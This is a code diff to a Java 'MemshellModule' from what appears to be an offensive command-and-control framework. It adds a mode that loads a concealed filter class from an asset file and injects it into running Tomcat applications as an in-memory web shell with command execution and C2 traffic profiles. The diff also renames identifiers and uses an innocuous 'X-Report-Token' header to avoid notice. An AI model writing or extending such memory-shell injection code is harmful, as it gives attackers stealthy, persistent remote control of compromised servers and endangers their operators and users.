@@ -1,4 +1,4 @@
-package wsnext.modules;
+package zq7kx.modules;
 
 import java.io.ByteArrayOutputStream;
 import java.io.InputStream;
@@ -29,9 +29,9 @@ import java.util.Set;
  */
 public class MemshellModule implements InvocationHandler {
 
-    private static final String DEFAULT_FILTER_NAME = "wsnext_ms";
-    private static final String DEFAULT_URL_PATTERN = "/wsnext-ms";
-    private static final String DEFAULT_HEADER = "X-Wsnext-Bind";
+    private static final String DEFAULT_FILTER_NAME = "zq7kx_ms";
+    private static final String DEFAULT_URL_PATTERN = "/zq7kx-ms";
+    private static final String DEFAULT_HEADER = "X-Report-Token";
     /** Last filter name used by inject/list/remove (WsRuntime creates a fresh instance per call). */
     private static volatile String lastFilterName = DEFAULT_FILTER_NAME;
 
@@ -59,10 +59,10 @@ public class MemshellModule implements InvocationHandler {
         out.put("supported", Boolean.TRUE);
         out.put("selfDeveloped", Boolean.TRUE);
         out.put("containers", new String[] {"tomcat"});
-        out.put("supports", new String[] {"info", "inject", "remove", "list"});
+        out.put("supports", new String[] {"info", "inject", "injectProfile", "remove", "list"});
         out.put("authHeader", DEFAULT_HEADER);
         out.put("urlPattern", DEFAULT_URL_PATTERN);
-        out.put("protocol", "JSON body (XOR secretKey), header password, op=ping|exec");
+        out.put("protocol", "builtin: JSON body (XOR secretKey), header password, op=ping|exec; injectProfile: same C2 traffic profile as the bound shell");
         return out;
     }
 
@@ -86,17 +86,42 @@ public class MemshellModule implements InvocationHandler {
     }
 
     public Object inject(Map args) {
-        Map<String, Object> out = new LinkedHashMap<String, Object>();
-        urlPattern = str(args.get("urlPattern"), DEFAULT_URL_PATTERN);
-        if (!urlPattern.startsWith("/")) {
-            urlPattern = "/" + urlPattern;
-        }
+        urlPattern = normalizeUrl(str(args.get("urlPattern"), DEFAULT_URL_PATTERN));
         filterName = str(args.get("filterName"), DEFAULT_FILTER_NAME);
         lastFilterName = filterName;
         password = str(args.get("password"), "");
         secretKey = str(args.get("secretKey"), "");
         headerName = str(args.get("headerName"), DEFAULT_HEADER);
+        return injectWithHandler(this, false);
+    }
 
+    /** Inject a memory shell that speaks the active C2 traffic profile (carrier + crypto chains). */
+    public Object injectProfile(Map args) {
+        urlPattern = normalizeUrl(str(args.get("urlPattern"), DEFAULT_URL_PATTERN));
+        filterName = str(args.get("filterName"), "zq7kx_profile");
+        lastFilterName = filterName;
+        Object rawSpec = args.get("spec");
+        if (!(rawSpec instanceof Map)) {
+            return error("spec map is required for injectProfile");
+        }
+        Object handler;
+        try {
+            byte[] bytes = zq7kx.WsRuntime.asset("pf.dat");
+            if (bytes == null || bytes.length == 0) {
+                return error("pf.dat asset missing");
+            }
+            zq7kx.WsRuntime.WsClassLoader loader = new zq7kx.WsRuntime.WsClassLoader();
+            Class<?> cls = loader.define("zq7kx.ProfileMemshellFilter", bytes);
+            handler = cls.newInstance();
+            cls.getMethod("configure", Map.class).invoke(handler, castMap(rawSpec));
+        } catch (Throwable t) {
+            return error("profile memshell init failed: " + describe(t));
+        }
+        return injectWithHandler(handler, true);
+    }
+
+    private Object injectWithHandler(Object handler, boolean profileMode) {
+        Map<String, Object> out = new LinkedHashMap<String, Object>();
         List<Object> injected = new ArrayList<Object>();
         List<Object> skipped = new ArrayList<Object>();
         List<Object> failed = new ArrayList<Object>();
@@ -112,7 +137,7 @@ public class MemshellModule implements InvocationHandler {
                         skipped.add(path);
                         continue;
                     }
-                    injectInto(ctx, path);
+                    injectInto(ctx, path, handler);
                     injected.add(path);
                 } catch (Throwable t) {
                     failed.add(path + ": " + describe(t));
@@ -124,9 +149,14 @@ public class MemshellModule implements InvocationHandler {
         out.put("success", Boolean.valueOf(!injected.isEmpty()));
         out.put("filterName", filterName);
         out.put("urlPattern", urlPattern);
-        out.put("headerName", headerName);
-        out.put("authRequired", Boolean.valueOf(password.length() > 0));
-        out.put("encrypted", Boolean.valueOf(secretKey.length() > 0));
+        if (profileMode) {
+            out.put("profileMemshell", Boolean.TRUE);
+            out.put("transport", "c2_profile");
+        } else {
+            out.put("headerName", headerName);
+            out.put("authRequired", Boolean.valueOf(password.length() > 0));
+            out.put("encrypted", Boolean.valueOf(secretKey.length() > 0));
+        }
         out.put("injected", injected);
         out.put("skipped", skipped);
         out.put("failed", failed);
@@ -183,7 +213,7 @@ public class MemshellModule implements InvocationHandler {
     // Tomcat context discovery & injection
     // ------------------------------------------------------------------
 
-    private void injectInto(Object ctx, String contextPath) throws Exception {
+    private void injectInto(Object ctx, String contextPath, Object handler) throws Exception {
         ClassLoader webCl = contextClassLoader(ctx);
         ClassLoader ifaceLoader = webCl != null ? webCl : Thread.currentThread().getContextClassLoader();
         reqIface = ifaceLoader.loadClass("javax.servlet.ServletRequest");
@@ -204,12 +234,13 @@ public class MemshellModule implements InvocationHandler {
         filterConfigClass = webCl.loadClass("org.apache.catalina.core.ApplicationFilterConfig");
         ctxClass = ctx.getClass();
 
-        Object proxy = Proxy.newProxyInstance(webCl, new Class<?>[] {filterIface}, this);
+        Object proxy = Proxy.newProxyInstance(webCl, new Class<?>[] {filterIface},
+                (InvocationHandler) handler);
 
         Object filterDef = filterDefClass.newInstance();
         filterDefClass.getMethod("setFilterName", String.class).invoke(filterDef, filterName);
         filterDefClass.getMethod("setFilterClass", String.class)
-                .invoke(filterDef, MemshellModule.class.getName());
+                .invoke(filterDef, handler.getClass().getName());
         filterDefClass.getMethod("setFilter", filterIface).invoke(filterDef, proxy);
         ctxClass.getMethod("addFilterDef", filterDefClass).invoke(ctx, filterDef);
 
@@ -246,6 +277,22 @@ public class MemshellModule implements InvocationHandler {
         }
     }
 
+
+    private static String normalizeUrl(String url) {
+        String u = url == null ? "" : url.trim();
+        if (u.length() == 0) {
+            u = DEFAULT_URL_PATTERN;
+        }
+        if (!u.startsWith("/")) {
+            u = "/" + u;
+        }
+        return u;
+    }
+
+    @SuppressWarnings("unchecked")
+    private static Map<String, Object> castMap(Object o) {
+        return (Map<String, Object>) o;
+    }
 
     private static String resolveFilterName(Map args) {
         Object raw = args == null ? null : args.get("filterName");
